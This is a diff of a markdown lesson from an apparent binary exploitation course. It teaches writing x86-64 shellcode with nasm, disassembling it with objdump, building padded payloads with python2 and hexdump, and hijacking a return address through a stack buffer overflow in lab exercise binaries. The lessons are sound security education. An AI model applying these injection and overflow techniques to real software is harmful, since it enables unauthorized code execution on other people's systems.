@@ -22,7 +22,7 @@ Once we have our string of machine code bytes, we need it to be present in the m
 
 ### Trigger
 
-After having placed our code inside the memory space of the target process, we need to force execution to jump at its beginning. We already know how to do that, by means of a stack-buffer-overflow, which we studied in the previous session.
+After having placed our code inside the memory space of the target process, we need to force execution to jump at its beginning. We already know how to do this, by means of a stack-buffer-overflow, which we studied in the previous session.
 
 ## "Shellcodes"
 
@@ -47,7 +47,7 @@ We can then use `nasm` to obtain a file with machine code:
 $ nasm exit_shellcode.nasm -o exit_shellcode.bin
 ```
 
-NOTE: `exit_shellcode.bin` is not an ELF:
+**NOTE:** `exit_shellcode.bin` is not an ELF:
 
 ```
 $ file exit_shellcode.bin
@@ -68,9 +68,11 @@ We would also like to be able to do the reverse of this: given a file that conta
 In [TODO: link to tools session], we learned to disassemble using `objdump`. By default, `objdump` expects a proper `ELF` executable and complains about our raw file:
 
 ```
-$ objdump -M intel -d exit_shellcode.bin
+$ objdump -d -M intel exit_shellcode.bin
 objdump: exit_shellcode.bin: file format not recognized
 ```
+
+We need to use the following command:
 
 ```
 $ objdump -D -b binary -m i386:x86-64 -M intel exit_shellcode.bin
@@ -92,7 +94,7 @@ Disassembly of section .data:
 * `-m i386:86-64`: the machine code inside the binary file is i386 (x86), 64 bits (usually, `objdump` gets this information from the ELF header).
 * `-M intel`: display ASM using Intel assembly syntax, as opposed to AT&T assembly syntax.
 
-We can also use `xxd` to inspect the byte values in the file, without dissasembling:
+We can also use a tool like `xxd` or `hexdump` to inspect the byte values in the file, without dissasembling:
 
 ```
 $ xxd exit_shellcode.bin
@@ -160,7 +162,7 @@ BITS 64
     ; We can't push 64 bit constants, but we can push 64 bit registers.
     mov rbx, `orld!\n`
     push rbx
-    mov rbx, 'Hello, w'
+    mov rbx, `Hello, w`
     push rbx
     mov rsi, rsp
     mov rdx, 14
@@ -182,20 +184,20 @@ Our vulnerable program first reads 128 bytes into a global buffer (line 8):
         read(0, machine_code, 128);
 ```
 
-So our shellcode-injecting payload needs to consist of the shellcode itself and some junk to pad the payload length to 128. So we first need to determine the shellcode size in bytes, then we use a tool like python to generate the string:
+Our shellcode-injecting payload needs to consist of the shellcode itself and some junk to pad the payload length to 128. First, we need to determine the shellcode size in bytes, then we use a tool like python to generate the string:
 
 ```
 $ wc -c hello_shellcode.bin
 42 hello_shellcode.bin
 
-$ python2 -c "print '$(python2 -c "print '$(hexdump -v -e '"\\" 1/1 "x%02x"' ./hello_shellcode.bin)' + (128 - 42) * 'A'"
+$ python2 -c "print '$(hexdump -v -e '"\\" 1/1 "x%02x"' ./hello_shellcode.bin)' + (128 - 42) * 'A'"
 ```
 
 TODO: address python2; it should die, but python3 is horrible at this task.
 
 We then move on to the second part of our exploit, in which we hijack control flow by exploiting a stack-buffer-overflow in which 128 bytes are read into a 16 byte buffer.
 
-```
+```c
         char buf[16];
         ...
         read(0, buf, 128);
@@ -213,7 +215,7 @@ $ objdump -d -M intel ./vuln
 ...
 ```
 
-We then determine the address of the global buffer which holds our code and craft our second payload (remember to reserve the bytes because our systems are little endian):
+We then determine the address of the global buffer which holds our code and craft our second payload (remember to reverse the bytes because our systems are little endian):
 
 ```
 $ nm ./vuln | grep machine_code
@@ -235,9 +237,12 @@ As you can see, even with simple exploits, payloads quickly become unwieldy. Our
 
 Even though we succeeded in printing our message, the program then ended abruptly with a _Segmentation fault_. Pause for a second to figure out why that is.
 
-...
+<details> 
+  <summary>Answer here</summary>
 
-Because we hijacked normal control flow, the program does not reach the end of the `main` function to terminate gracefully, but instead continues to attempt to execute instructions from the `machine_code` global var. We can help the program exit gracefully by extending our shellcode to also perform an `exit(0)` syscall after the `write`. Remember to check the size of the new shellcode and update the padding accordingly!
+  Because we hijacked normal control flow, the program does not reach the end of the `main` function to terminate gracefully, but instead continues to attempt to execute instructions from the `machine_code` global var. We can help the program exit gracefully by extending our shellcode to also perform an `exit(0)` syscall after the `write`. Remember to check the size of the new shellcode and update the padding accordingly!
+
+</details>
 
 ## 05. Tutorial: Debugging shellcodes
 
@@ -264,7 +269,7 @@ You are given a piece of assembly code that attempts to spawn a shell with the a
 
 ## 07. Challenge: shellcode on stack
 
-Up until now we have injected code into some memory area, then used a stack-buffer-overflow vulnerability to overwrite a saved return address and hijack control flow. If we think about it, the legitimately reserved buffer space on the stack _is_ a memory area and we could perform our attack using a single read - the overflowing one.
+Up until now we have injected code into some memory area, then used a stack-buffer-overflow vulnerability to overwrite a saved return address and hijack control flow. If we think about it, the legitimately reserved buffer space on the stack _is_ a memory area and we could perform our attack using a single read: the overflowing one.
 
 So our payload will consist of the bytes in our shellcode, then some junk to pad the rest of the space to the saved return, then the address of the buffer itself:
 
@@ -272,7 +277,24 @@ TODO illustrate
 
 Now that our shellcode is written on the stack, things become a little harder. Due to several factors (such as the fact that environment variables and command line arguments are placed by the loader on the stack), it is difficult to predict the address at which any value will be placed on the stack. For now, the binary will generously print it for us.
 
-You can observe the volatility of the stack by changing TODO
+You can observe the volatility of the stack by changing how you launch the program (rember that the path of the binary is considered a command line argument, namely `argv[0]` so it too gets placed on the stack, thus things change depending on what exact relative or absolute path we use):
+
+```
+$ ./vuln
+0x7fffffffd5d0
+$ ../07-challenge-shellcode-on-stack/vuln
+0x7fffffffd550
+$ ./vuln asdf
+0x7fffffffd5c0
+$ ./vuln asdfqwer
+0x7fffffffd5c0
+$ ./vuln asdfqwerasdfqwer
+0x7fffffffd5b0
+$ ./vuln asdf qwer
+0x7fffffffd5b0
+$ FOO=bar ./vuln
+0x7fffffffd5c0
+```
 
 ## 08. Challenge: shellcode after saved ret
 
